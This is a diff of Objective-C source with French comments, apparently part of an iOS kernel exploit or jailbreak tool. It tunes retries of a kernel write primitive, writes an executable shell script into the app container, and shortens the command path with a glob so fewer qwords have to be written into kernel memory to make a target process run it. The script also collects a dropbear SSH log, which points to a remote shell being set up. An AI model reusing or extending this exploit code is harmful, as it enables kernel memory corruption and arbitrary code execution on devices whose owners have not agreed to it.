@@ -2101,10 +2101,10 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 return KRWStatusPrimitiveFailed;
             };
             int (^sW)(uint64_t, uint64_t) = ^int(uint64_t a, uint64_t v) {
-                for (int i = 0; i < 5; i++) {
+                for (int i = 0; i < 8; i++) {
                     int st = krw_kwrite64_f2b(a, v);
                     if (st == KRWStatusOK) return st;
-                    usleep(300000);
+                    usleep(400000);
                 }
                 return KRWStatusPrimitiveFailed;
             };
@@ -2177,26 +2177,22 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             [script appendString:
                 @"cat /private/var/tmp/terminus_dropbear.log >> \"$P\" 2>&1\n"];
 
-            // chemin court d'abord : /private/var/tmp/T (19 octets, 3 qwords)
-            NSString *shortPath = @"/private/var/tmp/T";
-            NSString *longPath =
-                [NSTemporaryDirectory() stringByAppendingPathComponent:@"x"];
-            NSString *cmdPath = shortPath;
+            // le script : un nom unique dans le tmp du conteneur
+            NSString *scriptPath =
+                [NSTemporaryDirectory() stringByAppendingPathComponent:@"zq7"];
+            // la commande : un motif glob que le shell de la cible developpe
+            // vers /var/mobile/Containers/Data/Application/<UUID>/tmp/zq7
+            // (29 octets, 4 qwords, au lieu de 91 octets et 12 qwords)
+            NSString *cmdPath = @"/var/mobile/*/*/*/*/tmp/zq7";
             NSError *werr = nil;
-            BOOL wShort = [script writeToFile:shortPath atomically:YES
+            BOOL wShort = [script writeToFile:scriptPath atomically:YES
                                       encoding:NSUTF8StringEncoding
                                          error:&werr];
-            if (wShort) {
-                chmod(shortPath.fileSystemRepresentation, 0755);
-            } else {
-                cmdPath = longPath;
-                [script writeToFile:longPath atomically:YES
-                          encoding:NSUTF8StringEncoding error:nil];
-                chmod(longPath.fileSystemRepresentation, 0755);
-            }
+            chmod(scriptPath.fileSystemRepresentation, 0755);
             [self writeRunLog:[NSString stringWithFormat:
-                @"S42_SCRIPT court=%d chemin=%@ octets=%lu err=%@",
-                wShort ? 1 : 0, cmdPath, (unsigned long)script.length,
+                @"S42_SCRIPT ecrit=%d chemin=%@ commande=%@ octets=%lu "
+                @"err=%@", wShort ? 1 : 0, scriptPath, cmdPath,
+                (unsigned long)script.length,
                 werr.localizedDescription ?: @"-"]];
 
             // ---------- 1) la cible ----------
@@ -2457,7 +2453,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             // ---------- 6) la preuve ----------
             {
                 int ex = access(
-                    cmdPath.fileSystemRepresentation, F_OK);
+                    scriptPath.fileSystemRepresentation, F_OK);
                 [self writeRunLog:[NSString stringWithFormat:
                     @"S42_SCRIPT_PRESENT present=%d errno=%d",
                     (ex == 0) ? 1 : 0, errno]];
